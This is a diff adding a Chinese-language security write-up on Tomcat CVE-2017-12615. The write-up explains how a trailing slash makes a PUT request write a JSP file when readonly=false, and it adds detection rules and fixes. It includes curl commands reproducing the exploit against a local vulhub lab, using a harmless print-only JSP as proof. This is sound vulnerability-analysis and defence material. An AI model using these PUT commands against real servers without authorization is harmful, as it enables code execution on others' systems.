@@ -2,9 +2,154 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 192 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 193 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
+
+
+---
+## Tomcat CVE-2017-12615：尾部斜杠绕过 PUT
+
+- URL: https://www.souljian.cn/p/tomcat-cve-2017-12615-put-upload/
+- 分类: 漏洞
+- 标签: Tomcat、CVE-2017-12615、PUT、文件上传、RCE、漏洞应急
+- 发布: 2026-12-04 / 更新: 2026-12-04
+- 摘要: Tomcat 7.0.79 在 DefaultServlet readonly=false 时可被 PUT 写文件：给 .jsp 路径加个尾部斜杠就让请求落到 DefaultServlet，绕过 JSP 不可写的限制。本文含 404 与 201 的对照实测与排查方法。
+
+
+## 一句话结论
+
+Tomcat 7.0.0–7.0.79 在 `DefaultServlet` 的 `readonly=false` 时可被 PUT 直接写文件；而"JSP 不允许 PUT"这条限制只对 `.jsp` 后缀生效，给路径尾部加一个斜杠（`.jsp/`）就让请求落到了 `DefaultServlet` 而不是 `JspServlet`，于是 JSP 照样被写进 webapps。实测里同一个路径，不带斜杠返回 404、带斜杠返回 201，差别只在这个 `/`。这个洞**默认不成立**，得先有人把 `readonly` 显式改成 false。
+
+## 前提条件
+
+先把这件事说清楚，否则容易把"能 PUT"当成"必然可打"：
+
+- Tomcat 默认 `DefaultServlet` 的 `readonly` 是 `true`，此时 PUT/DELETE 一律拒绝，这条链根本不存在。
+- 只有 `conf/web.xml`（或应用自己的 `web.xml`）里把 `readonly` 显式改成 `false`，或者应用自带的 servlet 映射放开了写，才具备条件。vulhub 的 `tomcat/CVE-2017-12615` 场景就是这种配置。
+- 换句话说：**这个漏洞的根因是配置 + 映射差异的组合，不是"Tomcat 天生能写"**。排查时先看配置，能省掉大量无效验证。
+
+## 影响面
+
+| 项目 | 内容 |
+|---|---|
+| 受影响版本 | Tomcat 7.0.0 – 7.0.79 |
+| 相关分支 | Windows 上 8.5.19 也有对应问题 |
+| 编号关系 | 与 CVE-2017-12617 是同一问题的两个编号（7.0.x / 8.5.x） |
+| 触发前提 | `DefaultServlet` 的 `readonly=false` |
+| 后果 | 匿名写入任意文件到 webapps，写 JSP 即执行 |
+
+## 为什么尾部斜杠能绕
+
+Tomcat 的请求分发按映射匹配走，两条映射决定了这次实验的结果：
+
+- **`*.jsp` 映射到 `JspServlet`**。它是"编译器+执行器"，只接受编译执行，不实现 PUT。所以 PUT 一个 `.jsp` 时，请求落到 JspServlet，方法不被支持，直接拒绝。
+- **`/` 映射到 `DefaultServlet`**。它负责静态资源，实现了 PUT/DELETE，是否放行取决于 `readonly`。
+
+关键在匹配规则：`/proof.jsp` 精确命中 `*.jsp`；而 `/proof.jsp/` 因为结尾多了斜杠，不再是一个 `.jsp` 资源路径，`*.jsp` 的映射匹配不上，请求落到处理静态资源的 `DefaultServlet`。到了 `DefaultServlet` 手里，它做的事只是"把这个路径当作目标文件写下去"，尾部斜杠在规范化时被处理掉，最终落在 `proof.jsp` 这个文件名上。
+
+于是形成了这个看起来矛盾的结果：**同一个文件，加个斜杠就能写，不加就不能写**。绕过点不在内容、不在编码，而在"谁来处理这个请求"。这也是它能同时影响 7.0.x 与 8.5.x 的原因——两个分支的映射结构是一样的。
+
+## 实测
+
+环境：vulhub `tomcat/CVE-2017-12615`，Tomcat 7.0.79（Debian 镜像），容器 `cve-2017-12615-tomcat-1`，端口 8080。
+
+**第一条：基线对照，PUT 普通 `.jsp`（不带尾部斜杠）。**
+
+```bash
+curl -o /dev/null -w "%{http_code}" -X PUT http://127.0.0.1:8080/base.jsp --data-binary "test"
+```
+
+```text
+404
+```
+
+**第二条：同一动作，路径尾部加斜杠，内容是输出一句话的 JSP。**
+
+```bash
+curl -o /dev/null -w "%{http_code}" -X PUT http://127.0.0.1:8080/proof.jsp/ --data-binary "<% out.println(\"PROOF-12615\"); %>"
+```
+
+```text
+201
+```
+
+**第三条：访问写进去的文件。**
+
+```bash
+curl -m 5 http://127.0.0.1:8080/proof.jsp
+```
+
+页面输出：
+
+```text
+PROOF-12615
+```
+
+状态码：`200`。
+
+**第四条：容器内确认文件真的落地了。**
+
+```bash
+docker exec cve-2017-12615-tomcat-1 ls -l /usr/local/tomcat/webapps/ROOT/proof.jsp
+```
+
+```text
+-rw-r----- 1 root root 33 Dec  3 15:59 /usr/local/tomcat/webapps/ROOT/proof.jsp
+```
+
+读这四条：
+
+- `404` 不是"文件不存在"，而是方法不被该 servlet 接受的表现——**证明 `*.jsp` 那条路是堵的**。
+- `201` 是"已创建"，说明写操作成功，且写的是 JSP 内容。
+- 拿到 `200` 且页面输出 `PROOF-12615`，说明文件不但是普通文件，**还被 JspServlet 编译执行了**——这是从"能写文件"到"能执行代码"的分界线。
+- 最后一条把落地路径钉死：`webapps/ROOT/proof.jsp`，33 字节，属主 root。前面三条都是 HTTP 层推断，这条是文件系统的直接证据。
+
+注意我用的 JSP 只 `println` 一行字符串。验证"能执行"不需要 webshell，一行输出就够；留下可交互的后门反而是给自己添风险。
+
+## 怎么判断目标可能有这个洞
+
+```bash
+# 1) 版本线索（错误页、响应头里通常带版本）
+curl -sS -I --max-time 5 http://<target>:8080/
+
+# 2) OPTIONS：看 Allow 里有没有 PUT（返回内容需实测）
+curl -sS -i -X OPTIONS --max-time 5 http://<target>:8080/
+
+# 3) 配置侧：直接翻容器/主机上的 conf/web.xml
+grep -n -A3 'DefaultServlet' <tomcat>/conf/web.xml
+```
+
+判断顺序：
+
+1. **版本落在 7.0.0–7.0.79**（或 Windows 的 8.5.19）。版本号从错误页、响应头、`META-INF` 里都能取，取到什么算什么。
+2. **`OPTIONS` 的 `Allow` 头里是否出现 `PUT`**。出现了说明 `readonly` 大概率被改过；不出现也不等于安全——取决于 servlet 实现和前面的反代策略。
+3. **`readonly` 配置排查**最根本：`conf/web.xml` 里 `DefaultServlet` 的 `readonly` 参数值。这是唯一能确定的判据，也是唯一能提前排除大量误报的一步。应用自带 `web.xml` 覆盖的情况也要一起看。
+4. **对照探测**：对同一个不存在的小文件，分别 PUT 一次不带斜杠与带斜杠的路径，看状态码差异。这一步会在目标上留下文件，**必须先用 `readonly` 与授权情况判断能不能做，别在别人的生产环境上随手试**。
+
+## 检测与日志
+
+- **PUT 是强特征**：正常业务站点几乎不会对 Tomcat 发 PUT。access log 里出现 `PUT`，尤其目标是 `*.jsp` 或以 `/` 结尾的路径，直接拉出来看。
+- **状态码组合**：`404` 紧跟 `201` 是这条链的典型节奏——先用不带斜杠的路径探一下，再加斜杠写入。同一 IP 短时间内这两种请求成对出现，误报很低。
+- **路径特征**：以 `.jsp/`、`.jspx/` 结尾，或文件名带尾随斜杠、双重斜杠、`%2e`/`%2f` 变形的 PUT，都值得单独建规则。
+- **写入痕迹**：`webapps/` 下出现新的 `.jsp`/`.jspx` 文件，时间戳与可疑请求吻合，属主是 Tomcat 进程用户（本次实测里是 root，因为容器以 root 跑）。文件大小通常很小——一句话的 JSP 十几到几十字节。
+- 日志里 PUT 请求体是否被记录、记到什么程度，取决于容器与反代的配置，处置时以文件系统痕迹为主。
+
+## 修复
+
+1. **升级**：离开 7.0.0–7.0.79 区间；8.5.x 分支同理（Windows 8.5.19 的复现差异见实验 D）。这是最省事的解法。
+2. **把 `readonly` 改回 `true`**：`conf/web.xml` 里 `DefaultServlet` 的 `readonly` 参数设回 `true`，或直接删掉那段显式配置（默认就是 true）。这是根治这条链的关键一步——**没有 `readonly=false`，斜杠绕不过任何东西**。
+3. **应用层收口**：如果前端有反代/网关，禁掉 PUT/DELETE 到应用路径，只放行必要方法；规则命中与误伤要先在小流量上回归。
+4. **权限与目录**：Tomcat 降权运行（不要 root）、`webapps/` 对进程用户只读（部署时再写）、开启 `conf/Catalina/localhost` 下的 `Context` 只读属性。
+5. **验证修复**：按实测第一条与第二条重放——两个都应当失败，且 `webapps/` 下没有新文件。
+6. **按已失陷排查**：查 `webapps/` 下所有非发布物文件、`.jsp` 里可疑的一行式代码、JVM 子进程与出网记录；写完的 JSP 会被编译并在 `work/` 目录留下 class 缓存，这也是可用的痕迹。
+
+## 延伸阅读
+
+- [Tomcat AJP 文件读取（CVE-2020-1938）](https://www.souljian.cn/p/tomcat-ajp-file-read/)——同一个容器的另一个洞，从文件读取到命令执行的差别
+- [代码执行与命令执行的区别](https://www.souljian.cn/p/rce-code-execution-vs-command-execution/)——写文件为什么会变成执行代码
+- [Nginx 配置安全](https://www.souljian.cn/p/nginx-alias-traversal-crlf/)——前端反代怎么兜住 PUT 这类方法
+
 
 
 ---
